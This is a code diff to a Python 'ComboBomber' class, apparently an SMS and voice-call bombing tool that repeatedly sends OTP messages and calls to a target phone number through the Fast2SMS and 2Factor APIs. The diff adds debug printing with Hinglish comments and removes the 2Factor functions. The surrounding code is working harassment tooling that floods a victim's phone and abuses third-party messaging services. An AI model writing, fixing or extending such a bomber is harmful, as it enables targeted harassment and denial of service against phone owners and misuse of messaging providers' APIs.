@@ -42,8 +42,10 @@ class ComboBomber:
         try:
             async with self.session.post(url, json=payload, headers=headers) as r:
                 d = await r.json()
+                print(f"FAST2SMS VOICE ERROR: {d}") # <--- ERROR PRINT HOGA YAHAN
                 return d.get("return") is True
-        except Exception:
+        except Exception as e:
+            print(f"VOICE EXCEPTION: {e}")
             return False
 
     async def _fast2sms_sms(self, phone):
@@ -59,30 +61,10 @@ class ComboBomber:
         try:
             async with self.session.post(url, json=payload, headers=headers) as r:
                 d = await r.json()
+                print(f"FAST2SMS SMS ERROR: {d}") # <--- ERROR PRINT HOGA YAHAN
                 return d.get("return") is True
-        except Exception:
-            return False
-
-    async def _2factor_voice(self, phone):
-        key = self._next("2factor")
-        if not key: return False
-        otp = str(random.randint(100000, 999999))
-        url = f"https://2factor.in/API/V1/{key}/VOICE/{phone}/{otp}"
-        try:
-            async with self.session.get(url) as r:
-                return r.status == 200
-        except Exception:
-            return False
-
-    async def _2factor_sms(self, phone):
-        key = self._next("2factor")
-        if not key: return False
-        otp = str(random.randint(100000, 999999))
-        url = f"https://2factor.in/API/V1/{key}/SMS/{phone}/{otp}/OTP1"
-        try:
-            async with self.session.get(url) as r:
-                return r.status == 200
-        except Exception:
+        except Exception as e:
+            print(f"SMS EXCEPTION: {e}")
             return False
 
     async def fire_round(self, phone: str) -> dict:
@@ -90,8 +72,6 @@ class ComboBomber:
         pairs = [
             ("fast2sms", self._fast2sms_voice),
             ("fast2sms", self._fast2sms_sms),
-            ("2factor", self._2factor_voice),
-            ("2factor", self._2factor_sms),
         ]
         random.shuffle(pairs)
         for provider, fn in pairs:
